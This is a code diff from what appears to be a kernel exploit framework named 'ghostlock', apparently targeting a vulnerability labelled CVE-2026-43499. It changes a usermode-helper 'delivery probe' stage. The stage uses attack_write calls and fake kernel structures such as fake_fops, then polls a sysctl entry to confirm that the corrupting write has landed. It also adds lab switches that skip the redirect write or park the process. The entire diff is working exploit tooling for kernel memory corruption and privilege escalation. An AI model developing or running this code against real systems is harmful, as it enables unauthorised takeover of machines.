@@ -1161,10 +1161,34 @@ namespace ghostlock::session::backend {
                                     memory::WriteRequest::make_value(
                                             delivery_target,
                                             prepared + support::kDeliveryProbeOff);
+                            /* In-process, the same shape W1 uses: its ladder runs many in-process
+                             * routes per boot with fresh anchor slots. A parked child defers the
+                             * walk's store (measured 2026-12-12: not visible for 200 ms, while
+                             * an in-process W1 lands before its verify). */
+                            int32_t before = 0;
+                            const bool have_before = read_ngroups_max(&before);
                             (void) Cve2026_43499Policy::template attack_write<M>(
                                     session, probe_request, "delivery probe");
-                            int32_t seen = 0;
-                            if (!read_ngroups_max(&seen)) {
+                            /* The walk's store can land after the route
+                             * status reports (measured 2026-12-12 on the
+                             * diting: the entry had not changed 2 s after the
+                             * route, yet held the value later). Wait, bounded,
+                             * for the entry to change away from its pre-write
+                             * value. */
+                            int32_t seen = before;
+                            int32_t waited_ms = 0;
+                            constexpr long kProbePollNs = 2L * 1000L * 1000L;
+                            constexpr int32_t kProbePollMs = 2;
+                            for (int32_t wait = 0; wait < 1000; wait++) {
+                                struct timespec tick{0, kProbePollNs};
+                                (void) nanosleep(&tick, nullptr);
+                                waited_ms += kProbePollMs;
+                                int32_t now = 0;
+                                if (!read_ngroups_max(&now)) break;
+                                seen = now;
+                                if (!have_before || now != before) break;
+                            }
+                            if (!have_before) {
                                 pr_warning("umh stage: delivery probe read "
                                            "failed errno=%d (probe %d/%d)\n",
                                            errno, probe, kDeliveryProbeAttempts);
@@ -1172,6 +1196,8 @@ namespace ghostlock::session::backend {
                             }
                             delivered = static_cast<uint32_t>(seen) ==
                                         plan.probe_sentinel;
+                            pr_info("umh stage: delivery probe waited %dms\n",
+                                    waited_ms);
                             pr_info("umh stage: delivery probe %d/%d "
                                     "sentinel=0x%x seen=0x%x %s\n", probe,
                                     kDeliveryProbeAttempts,
@@ -1186,11 +1212,17 @@ namespace ghostlock::session::backend {
                     /* The entry ends at the W1 scratch on every path: one
                      * page-free value write with the exact value W1 uses, so
                      * nothing reads the candidate page again. */
-                    const memory::WriteRequest redirect =
-                            memory::WriteRequest::make_value(delivery_target,
-                                                             scratch_value);
-                    (void) Cve2026_43499Policy::template attack_write<M>(
-                            session, redirect, "delivery probe redirect");
+                    const bool lab_no_redirect = [] {
+                        const char *v = getenv("GHOSTLOCK_LAB_PROBE_NO_REDIRECT");
+                        return v != nullptr && v[0] == '1';
+                    }();
+                    if (!lab_no_redirect) {
+                        const memory::WriteRequest redirect =
+                                memory::WriteRequest::make_value(delivery_target,
+                                                                 scratch_value);
+                        (void) Cve2026_43499Policy::template attack_write<M>(
+                                session, redirect, "delivery probe redirect");
+                    }
                     /* The page-free writes install a page-free layout; put
                      * the prepared page's route state back for the insert. */
                     session.heap.current.base = saved_base;
@@ -1202,6 +1234,16 @@ namespace ghostlock::session::backend {
                     session.heap.current.fake_right = saved_right;
                     session.heap.current.fake_left = saved_left;
                     session.heap.current.fake_fops = saved_fops;
+                    /* Lab lever (2026-12-12): park after the probe so a crash
+                     * can be attributed to the probe or the insert. */
+                    if (const char *probe_stop = getenv("GHOSTLOCK_LAB_PROBE_STOP")) {
+                        if (probe_stop[0] == '1') {
+                            pr_info("lab: probe stop delivered=%d, parking\n",
+                                    delivered ? 1 : 0);
+                            fflush(stdout);
+                            for (;;) pause();
+                        }
+                    }
                     if (!delivered) {
                         pr_warning("umh stage: delivery probe: page not "
                                    "delivered (attempt %d/%d)\n", attempt,
